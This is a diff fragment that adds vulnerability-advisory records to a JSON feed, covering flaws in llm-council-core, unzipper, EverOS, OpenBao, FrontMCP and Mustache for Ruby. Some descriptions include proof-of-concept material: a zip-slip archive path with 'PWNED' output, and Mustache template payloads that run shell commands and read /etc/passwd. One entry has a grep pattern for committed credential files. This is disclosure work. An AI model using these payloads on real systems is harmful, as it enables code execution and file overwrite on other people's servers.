+          "cve": "CVE-2026-62373",
+          "cwe": "CWE-502",
+          "sev": "medium",
+          "note": "OpenDJ: OpenAM JMX MBean-argument deserialization without a serial filter"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-77304",
+      "ghsaId": "GHSA-fpxw-qr53-pxfp",
+      "cve": "CVE-2026-77304",
+      "cwe": "CWE-200",
+      "sev": "medium",
+      "summary": "LLM Council: verify() transmits committed credential files (.env, .npmrc, .yarnrc) to third-party LLM providers",
+      "description": "### Impact\n\n`llm-council-core`'s `verify()` assembles a prompt from file contents read out of a git snapshot and sends it to the configured third-party LLM provider(s) (OpenRouter, Anthropic, OpenAI, …). Two independent defects caused **committed credential files to be included in that prompt**, and therefore transmitted off-machine (CWE-200).\n\n**1. `target_paths=None` bypassed all filtering (#543).** The text/garbage filters ran only when a caller passed an explicit `target_paths`. With `target_paths` omitted — the **default** at both `run_verification()` and the MCP `verify` tool — the pipeline ran `git diff-tree --name-only` and passed the result straight to the file fetcher: no text check, no garbage check, no warning. **Any commit that merely touched a `.env` transmitted its full contents**, along with binary blobs and lockfiles.\n\n**2. Credential files on the text allowlist (#540).** `TEXT_EXTENSIONS` contained `.env`, `.env.example`, `.env.sample`, and — not identified in the original report — **`.npmrc`** and **`.yarnrc`** (which routinely hold `//registry.npmjs.org/:_authToken=…`). `secrets.yaml`/`secrets.yml` rode in via the `.yaml`/`.yml` entries.\n\n**Who is impacted — and the bound.** Only content **committed to git** is reachable: every byte is read via `git cat-file` / `git show <sha>:<path>`, never the filesystem. An untracked or `.gitignore`d `.env` — the common case, holding a developer's real keys — was never readable. There is no remote attacker; disclosure is caused by the operator's own `verify`/`gate` invocation. So the affected party is anyone who **committed a credential file and then ran `verify`/`gate`/MCP `verify` over a commit that touched it**.\n\n**> If that is you, rotate the affected credentials.** They were already in your git history (which is not a secret store) and were arguably compromised before Council read them; Council widened the exposure, it did not create it.\n\n**How to check whether you were affected** (affected users cannot be enumerated — the prompts went to third parties and no telemetry is collected on their contents):\n\n```bash\n# 1. Were credential files ever committed?\ngit log --all --diff-filter=A --name-only --pretty=format: \\\n  | sort -u | grep -Ei '(^|/)(\\.env($|\\.)|\\.npmrc|\\.yarnrc|\\.pypirc|secrets\\.ya?ml|\\.git-credentials|id_rsa)'\n\n# 2. Did a verify run touch a commit that contained them?\n#    Local verification transcripts record snapshot_id per run.\nls .council/logs/ 2>/dev/null && grep -rl \"snapshot_id\"",
+      "publishedAt": "2026-12-07T22:40:50Z",
+      "updatedAt": "2026-12-07T22:40:53Z",
+      "url": "https://github.com/advisories/GHSA-fpxw-qr53-pxfp",
+      "references": [
+        "https://github.com/amiable-dev/llm-council/security/advisories/GHSA-fpxw-qr53-pxfp",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-77304",
+        "https://github.com/amiable-dev/llm-council/issues/540",
+        "https://github.com/amiable-dev/llm-council/issues/543",
+        "https://github.com/amiable-dev/llm-council/pull/564",
+        "https://github.com/amiable-dev/llm-council/pull/565",
+        "https://github.com/amiable-dev/llm-council/commit/548d5f0b70175c8e1250e35bf8e5f29693bc3536",
+        "https://github.com/amiable-dev/llm-council/commit/64188d47c4238819a33f2f5c5d9addba264b1d1d",
+        "https://github.com/amiable-dev/llm-council/releases/tag/v0.39.0",
+        "https://github.com/advisories/GHSA-fpxw-qr53-pxfp"
+      ],
+      "patchUrls": [
+        "https://github.com/amiable-dev/llm-council/pull/564",
+        "https://github.com/amiable-dev/llm-council/pull/565",
+        "https://github.com/amiable-dev/llm-council/commit/548d5f0b70175c8e1250e35bf8e5f29693bc3536",
+        "https://github.com/amiable-dev/llm-council/commit/64188d47c4238819a33f2f5c5d9addba264b1d1d"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "llm-council-core",
+          "ge": "0.22.0",
+          "lt": "0.39.0",
+          "id": "CVE-2026-77304",
+          "ghsaId": "GHSA-fpxw-qr53-pxfp",
+          "cve": "CVE-2026-77304",
+          "cwe": "CWE-200",
+          "sev": "medium",
+          "note": "LLM Council: verify() transmits committed credential files (.env, .npmrc, .yarnrc) to third-party LLM providers"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-59972",
+      "ghsaId": "GHSA-2756-j7rr-9464",
+      "cve": "CVE-2026-59972",
+      "cwe": "CWE-22",
+      "sev": "high",
+      "summary": "unzipper: Zip Slip Arbitrary File Write via Sibling-Prefix Path Validation Bypass",
+      "description": "A path traversal vulnerability exists in `unzipper` (latest version 0.12.3) that allows ZIP archive entries to be written outside the intended extraction directory.\n\nAlthough CVE-2018-1002203 addressed classic `../../` traversal attacks, the current protection relies on a string-prefix check that does not enforce directory boundaries. An attacker can craft archive entries that escape into sibling directories whose names share the extraction directory's prefix.\n\nFor example:\n\n* Extraction directory: `/tmp/dest`\n* Malicious archive entry: `../dest-evil/escaped.txt`\n\nThis results in a file being written to:\n\n```text\n/tmp/dest-evil/escaped.txt\n```\n\nwhich is outside the intended extraction root.\n\n## Affected Versions\n\n* All versions up to and including `0.12.3`\n* No patched version currently available\n\n## Vulnerability Type\n\n* CWE-22: Improper Limitation of a Pathname to a Restricted Directory (\"Path Traversal\")\n* Zip Slip / Arbitrary File Write\n\n## Root Cause\n\nIn `lib/extract.js`:\n\n```js\nopts.path = path.resolve(path.normalize(opts.path));\n\nconst extractPath = path.join(\n  opts.path,\n  entry.path.replace(/\\\\/g, '/')\n);\n\nif (extractPath.indexOf(opts.path) != 0) {\n  return cb();\n}\n```\n\nThe validation only checks whether the resulting path begins with the destination string.\n\nExample:\n\n```text\nDestination: /srv/out\nTarget Path: /srv/out-evil/file.txt\n```\n\nSince `/srv/out-evil/file.txt` begins with `/srv/out`, the check succeeds even though the file is outside the extraction root.\n\nA similar validation issue exists in `lib/Open/directory.js`.\n\n## Proof of Concept\n\nCreate a ZIP archive containing:\n\n```text\n../dest-evil/escaped.txt\n```\n\nand extract it using:\n\n```js\nconst unzipper = require('unzipper');\nconst fs = require('fs');\n\nfs.createReadStream('evil.zip')\n  .pipe(unzipper.Extract({ path: '/tmp/dest' }));\n```\n\nObserved output:\n\n```text\nescaped OUTSIDE dest?       true => PWNED: unzipper sibling-prefix zip-slip\nclassic ../../ blocked?     true\nintended dest contents:     []\n>>> VULNERABLE: file written outside extraction root\n```\n\nThe classic `../../` vector remains blocked, demonstrating that this is a bypass of the existing mitigation rather than the original CVE-2018-1002203 issue.\n\n## Impact\n\nApplications that extract untrusted ZIP archives using `unzipper` may allow attackers to write files outside the intended extraction directory.\n\nPotential consequences include:\n\n* Overwriting application files\n* Creating attacker-controlled files in adjacent directories\n",
+      "publishedAt": "2026-12-07T22:12:24Z",
+      "updatedAt": "2026-12-07T22:12:28Z",
+      "url": "https://github.com/advisories/GHSA-2756-j7rr-9464",
+      "references": [
+        "https://github.com/ZJONSSON/node-unzipper/security/advisories/GHSA-2756-j7rr-9464",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-59972",
+        "https://github.com/ZJONSSON/node-unzipper/commit/dd164d828787396d3b657ec08291dac885c11c87",
+        "https://github.com/advisories/GHSA-2756-j7rr-9464"
+      ],
+      "patchUrls": [
+        "https://github.com/ZJONSSON/node-unzipper/commit/dd164d828787396d3b657ec08291dac885c11c87"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "unzipper",
+          "lt": "0.12.4",
+          "id": "CVE-2026-59972",
+          "ghsaId": "GHSA-2756-j7rr-9464",
+          "cve": "CVE-2026-59972",
+          "cwe": "CWE-22",
+          "sev": "high",
+          "note": "unzipper: Zip Slip Arbitrary File Write via Sibling-Prefix Path Validation Bypass"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-115875",
+      "ghsaId": "GHSA-grm3-hcqf-hm28",
+      "cve": "CVE-2026-115875",
+      "cwe": "CWE-22",
+      "sev": "high",
+      "summary": "EverOS: Path traversal in the knowledge document upload via unvalidated filename",
+      "description": "**Action: upgrade to `everos` 1.2.1.** Every release except `1.1.4` is affected — see the table below for the exact ranges.\n\n### Impact\n\nThe knowledge document upload used the client-supplied filename to build the path where the original file is stored, without validating it. A filename containing `..` or an absolute path could therefore place the uploaded bytes outside the document directory — anywhere the server process is able to write.\n\nAffected endpoints — the document create and replace routes under `/knowledge/documents`, on whichever API prefix a given release serves (`/api/v1` in all affected versions, `/api/v2` additionally from 1.2.0):\n\n- `POST /knowledge/documents`\n- `PUT /knowledge/documents/{doc_id}`\n\nThe trigger is the filename itself, so an installation is affected whenever it ingests documents from a source it does not control.\n\n### Affected versions\n\nVersion numbers refer to the `everos` releases on **PyPI**.\n\n| Version | Status |\n|---|---|\n| `<= 1.1.3` | affected |\n| `1.1.4` | not affected |\n| `1.2.0` | affected |\n| `>= 1.2.1` | fixed |\n\nThe fix first shipped in `1.1.4`. `1.2.0` was built without it and reintroduced the issue; `1.2.1` restores it. This is why the affected range is not simply \"everything before 1.2.1\" — `1.1.4` users are already protected, and `1.2.0` users are not.\n\n### Patches\n\nUpgrade to **1.2.1**:\n\n```\npip install --upgrade everos\n```\n\nInstalling from source: check out `v1.2.1` or later.\n\nThe uploaded filename is now reduced to a safe basename, and the resolved target is verified to stay inside the document's `_original/` directory before any filesystem write. The read path that reconstructs the stored filename is validated the same way.\n\n### Workarounds\n\nIf you cannot upgrade:\n\n- Sanitise upload filenames before they reach EverOS — strip path separators and reduce each filename to its basename.\n- Run the server as an unprivileged user whose writable set excludes shell profiles, scheduled-task directories, and anything EverOS reads back as trusted input. This limits impact without removing the traversal.\n\n### Credits\n\nReported by [@ImDuong](https://github.com/ImDuong).",
+      "publishedAt": "2026-12-07T20:17:25Z",
+      "updatedAt": "2026-12-07T20:17:28Z",
+      "url": "https://github.com/advisories/GHSA-grm3-hcqf-hm28",
+      "references": [
+        "https://github.com/EverMind-AI/EverOS/security/advisories/GHSA-grm3-hcqf-hm28",
+        "https://github.com/EverMind-AI/EverOS/pull/366",
+        "https://github.com/EverMind-AI/EverOS/commit/42629dfd4d06dc833cb662a6592aa4cb8e69828b",
+        "https://github.com/EverMind-AI/EverOS/releases/tag/v1.2.1",
+        "https://github.com/advisories/GHSA-grm3-hcqf-hm28"
+      ],
+      "patchUrls": [
+        "https://github.com/EverMind-AI/EverOS/pull/366",
+        "https://github.com/EverMind-AI/EverOS/commit/42629dfd4d06dc833cb662a6592aa4cb8e69828b"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "everos",
+          "lt": "1.1.4",
+          "id": "CVE-2026-115875",
+          "ghsaId": "GHSA-grm3-hcqf-hm28",
+          "cve": "CVE-2026-115875",
+          "cwe": "CWE-22",
+          "sev": "high",
+          "note": "EverOS: Path traversal in the knowledge document upload via unvalidated filename"
+        },
+        {
+          "ecosystem": "pip",
+          "name": "everos",
+          "ge": "1.2.0rc1",
+          "lt": "1.2.1",
+          "id": "CVE-2026-115875",
+          "ghsaId": "GHSA-grm3-hcqf-hm28",
+          "cve": "CVE-2026-115875",
+          "cwe": "CWE-22",
+          "sev": "high",
+          "note": "EverOS: Path traversal in the knowledge document upload via unvalidated filename"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-104088",
+      "ghsaId": "GHSA-rh46-vc3j-w2w3",
+      "cve": "CVE-2026-104088",
+      "cwe": "CWE-863",
+      "sev": "critical",
+      "summary": "OpenBao - Internal Operation Dispatching Leads to Token Creation",
+      "description": "### Impact\n\nOpenBao's request handling mechanism did not validate operation type when non-HTTP API requests were created, such as with inline authentication and workflows. Certain internal operation types would result in token issues when handled as a login request. While these operations would by default not specify policies, identity entity resolution would still occur, potentially leading to attached policies on this token. All existing community-maintained plugins did not perform policy resolution on any internal operations and thus token scope would be limited.\n\n### Patches\n\nThis has been patched in v2.6.2.\n\n### Credits\n\nGia Bui (@yabeow) from Calif.io reported the inline auth problem and expanded impact was disclosed by @cipherboy.",
+      "publishedAt": "2026-12-07T20:15:04Z",
+      "updatedAt": "2026-12-07T20:15:07Z",
+      "url": "https://github.com/advisories/GHSA-rh46-vc3j-w2w3",
+      "references": [
+        "https://github.com/openbao/openbao/security/advisories/GHSA-rh46-vc3j-w2w3",
+        "https://github.com/openbao/openbao/pull/3831",
+        "https://github.com/openbao/openbao/pull/3832",
+        "https://github.com/openbao/openbao/commit/1dd5a82ae1964bb95efc7e22d532d8516d639187",
+        "https://github.com/openbao/openbao/commit/5b2d1a7575183d35a5e2566ad2edd9fec799e5b5",
+        "https://github.com/openbao/openbao/releases/tag/v2.6.2",
+        "https://github.com/advisories/GHSA-rh46-vc3j-w2w3"
+      ],
+      "patchUrls": [
+        "https://github.com/openbao/openbao/pull/3831",
+        "https://github.com/openbao/openbao/pull/3832",
+        "https://github.com/openbao/openbao/commit/1dd5a82ae1964bb95efc7e22d532d8516d639187",
+        "https://github.com/openbao/openbao/commit/5b2d1a7575183d35a5e2566ad2edd9fec799e5b5"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/openbao/openbao",
+          "le": "1.1.5",
+          "id": "CVE-2026-104088",
+          "ghsaId": "GHSA-rh46-vc3j-w2w3",
+          "cve": "CVE-2026-104088",
+          "cwe": "CWE-863",
+          "sev": "critical",
+          "note": "OpenBao - Internal Operation Dispatching Leads to Token Creation"
+        },
+        {
+          "ecosystem": "go",
+          "name": "github.com/openbao/openbao/v2",
+          "lt": "2.6.2",
+          "id": "CVE-2026-104088",
+          "ghsaId": "GHSA-rh46-vc3j-w2w3",
+          "cve": "CVE-2026-104088",
+          "cwe": "CWE-863",
+          "sev": "critical",
+          "note": "OpenBao - Internal Operation Dispatching Leads to Token Creation"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-67533",
+      "ghsaId": "GHSA-8q49-2h5h-434x",
+      "cve": "CVE-2026-67533",
+      "cwe": "CWE-918",
+      "sev": "medium",
+      "summary": "FrontMCP: Server-Side Request Forgery (SSRF) in the OpenAPI adapter spec-change poller",
+      "description": "## Summary\n\nThe OpenAPI adapter's spec-change **poller** (`OpenApiSpecPoller`) re-fetched the\nconfigured spec `url` on a timer using a raw global `fetch()`, bypassing the SSRF\nguard (`safeFetch` / `assertUrlSafe`) that `OpenAPIToolGenerator.fromURL()` applies\nto the initial spec load. As a result, the pinning/DNS-resolution hardening delivered\nvia `mcp-from-openapi >= 2.5.0` (advisory GHSA-65h7-9wrw-629c) protected the initial\nload but **not** the recurring poll of the same URL. When polling is enabled against\nan untrusted or attacker-influenceable spec URL, this is an unguarded SSRF vector.\n\n## Details\n\nThe initial spec load is guarded. `OpenapiAdapter` resolves a secure `refResolution`\npolicy and passes it to the guarded loader:\n\n```ts\n// libs/adapters/src/openapi/openapi.adapter.ts — initializeGenerator()\nreturn await OpenAPIToolGenerator.fromURL(this.options.url, {\n  // ...\n  followRedirects: this.options.loadOptions?.followRedirects ?? false,\n  refResolution, // secure default: external $refs off, internal targets blocked\n});\n```\n\nBut the poller — which re-fetches **the same URL** on every interval — did not:\n\n```ts\n// libs/adapters/src/openapi/openapi-spec-poller.ts — doFetch() (vulnerable, <= 1.5.5)\nconst controller = new AbortController();\nconst timeout = setTimeout(() => controller.abort(), this.fetchTimeoutMs);\ntry {\n  const response = await fetch(this.url, {   // <-- raw global fetch, no SSRF guard\n    headers,\n    signal: controller.signal,\n  });\n  // ...hash the body, fire onChanged...\n}\n```\n\nBecause `doFetch()` never called `safeFetch`, none of the guard's protections applied\nto the polled request:\n\n- no allow-list / block-list enforcement (`allowedHosts` / `blockedHosts`);\n- no internal/private/loopback/link-local/CGNAT/cloud-metadata IP blocking;\n- no DNS resolution of the hostname (so a DNS name that resolves to an internal IP,\n  e.g. `http://127.0.0.1.nip.io/`, was reached);\n- no connection **pinning** to the validated IP (DNS-rebinding TOCTOU);\n- no per-hop re-validation of HTTP redirects.\n\nThis is the identical threat model to `fromURL()` / external `$ref` resolution\n(GHSA-65h7-9wrw-629c), applied to a request path that the fix for that advisory did\nnot cover.\n\n## Impact\n\nA server that enables spec polling against an untrusted or attacker-influenceable\nspec URL will, on every poll interval, issue a server-side `GET` to whatever host the\nURL (or a DNS name it resolves to, or a redirect it returns) points at — including\ninternal-only addr",
+      "publishedAt": "2026-07-24T22:40:00Z",
+      "updatedAt": "2026-12-07T19:41:49Z",
+      "url": "https://github.com/advisories/GHSA-8q49-2h5h-434x",
+      "references": [
+        "https://github.com/agentfront/frontmcp/security/advisories/GHSA-8q49-2h5h-434x",
+        "https://github.com/agentfront/frontmcp/pull/510",
+        "https://github.com/agentfront/frontmcp/commit/077201e109bf6f45dbc85c36d6bd77ded18ab13e",
+        "https://github.com/agentfront/frontmcp/releases/tag/v1.5.6",
+        "https://github.com/advisories/GHSA-8q49-2h5h-434x"
+      ],
+      "patchUrls": [
+        "https://github.com/agentfront/frontmcp/pull/510",
+        "https://github.com/agentfront/frontmcp/commit/077201e109bf6f45dbc85c36d6bd77ded18ab13e"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@frontmcp/adapters",
+          "lt": "1.5.6",
+          "id": "CVE-2026-67533",
+          "ghsaId": "GHSA-8q49-2h5h-434x",
+          "cve": "CVE-2026-67533",
+          "cwe": "CWE-918",
+          "sev": "medium",
+          "note": "FrontMCP: Server-Side Request Forgery (SSRF) in the OpenAPI adapter spec-change poller"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-130001",
+      "ghsaId": "GHSA-5hrj-7fc3-cmx9",
+      "cve": "CVE-2026-130001",
+      "cwe": "CWE-470",
+      "sev": "critical",
+      "summary": "Mustache for Ruby: RCE using built-in method access",
+      "description": "## Summary\n\nMustache for Ruby prior to version **1.1.3** allowed access to reflection/metaprogramming methods.\nAn attacker controlling the template string can achieve arbitrary code execution without any additional requirements.\n\n## Details\nMustache is often suggested as a safe simple template language to avoid SSTI vulnerabilities.[^1] [^2]\n\nMustache for Ruby prior to version **1.1.3** did not properly restrict access to reflection/metaprogramming methods which could be used to access objects and functions not directly passed to the template engine.\n\nUsing `class`, `superclass` and `subclasses` allows combining multiple built-in functions to demonstrate RCE on Ruby 3.3+ without external dependencies or configuration requirements.\n\nAdditional methods provided by the application or installed gems can further expand the attack surface but exploitation was proven without them.\n\n## PoC\nAll discovered payloads were tested using `ruby -e` shell commands with `mustache` as the only explicitly required gem:\n\n```bash\nruby -e 'require \"mustache\"; puts Mustache.render(\"PAYLOAD GOES HERE\")'\n```\n\nThis template allows arbitrary code execution on Ruby 3.3+:\n\n```mustache\n{{#class.class.superclass.superclass.superclass}}\n    {{#subclasses}}\n        {{#subclasses}}\n            {{#pipe.rotate.first}}\n                {{#syswrite}}\n                    system(\"sleep 5\")\n                    puts 1337*1337\n                {{/syswrite}}\n                fd={{fileno}}\n                {{close}}\n            {{/pipe.rotate.first}}\n        {{/subclasses}}\n    {{/subclasses}}\n{{/class.class.superclass.superclass.superclass}}\n{{#class.class.superclass.superclass.superclass}}\n    {{#subclasses}}\n        {{#subclasses}}\n            {{#from_path}}/proc/self/fd/15{{/from_path}}\n        {{/subclasses}}\n    {{/subclasses}}\n{{/class.class.superclass.superclass.superclass}}\n```\n\nThis template allows error-based file read or file upload to RCE escalation on Ruby 3.3+:\n\n```mustache\n{{#class.class.superclass.superclass}}\n    {{#subclasses}}\n        {{#from_path}}/etc/passwd{{/from_path}}\n    {{/subclasses}}\n{{/class.class.superclass.superclass}}\n```\n\nThis template allows access to the `require` function which can also be used as a file upload to RCE escalation:\n\n```mustache\n{{#class.class.superclass.superclass}}\n\t{{#included_modules}}\n\t\t{{#require}}../uploads/payload.rb{{/require}}\n\t{{/included_modules}}\n{{/class.class.superclass.superclass}}\n```\n\nThis template can be used as a file upload to RCE es",
+      "publishedAt": "2026-11-18T16:28:29Z",
+      "updatedAt": "2026-12-07T18:14:13Z",
+      "url": "https://github.com/advisories/GHSA-5hrj-7fc3-cmx9",
+      "references": [
+        "https://github.com/mustache/mustache/security/advisories/GHSA-5hrj-7fc3-cmx9",
+        "https://github.com/mustache/mustache/commit/b015f866942a6eb45ce4d34009f2ba6ff16ce4c1",
+        "https://hackerone.com/reports/423541",
+        "https://portswigger.net/knowledgebase/papers/serversidetemplateinjection.pdf",
+        "https://github.com/mustache/mustache/commit/2bf0a2c2432c3bf19eab94e836d0673a56af3967",
+        "https://github.com/mustache/mustache/commit/6f0b0a27a86499fee79b7f9973439efc0a49b56d",
+        "https://github.com/mustache/mustache/commit/bb646c7a5d64bfc3eb73382ef0eb8e145bbb1e52",
+        "https://github.com/rubysec/ruby-advisory-db/blob/master/gems/mustache/CVE-2026-130001.yml",
+        "https://www.cve.org/CVERecord?id=CVE-2026-130001",
+        "https://github.com/advisories/GHSA-5hrj-7fc3-cmx9"
+      ],
+      "patchUrls": [
+        "https://github.com/mustache/mustache/commit/b015f866942a6eb45ce4d34009f2ba6ff16ce4c1",
+        "https://github.com/mustache/mustache/commit/2bf0a2c2432c3bf19eab94e836d0673a56af3967",
+        "https://github.com/mustache/mustache/commit/6f0b0a27a86499fee79b7f9973439efc0a49b56d",
+        "https://github.com/mustache/mustache/commit/bb646c7a5d64bfc3eb73382ef0eb8e145bbb1e52"
+      ],
+      "packages": [
+        {
+          "ecosystem": "rubygems",
+          "name": "mustache",
+          "lt": "1.1.3",
+          "id": "CVE-2026-130001",
+          "ghsaId": "GHSA-5hrj-7fc3-cmx9",
+          "cve": "CVE-2026-130001",
+          "cwe": "CWE-470",
+          "sev": "critical",
+          "note": "Mustache for Ruby: RCE using built-in method access"
+        }
+      ],
+      "kev": false,
+      "epss": 0
     },
     {
       "id": "GHSA-4grx-2x9w-596c",
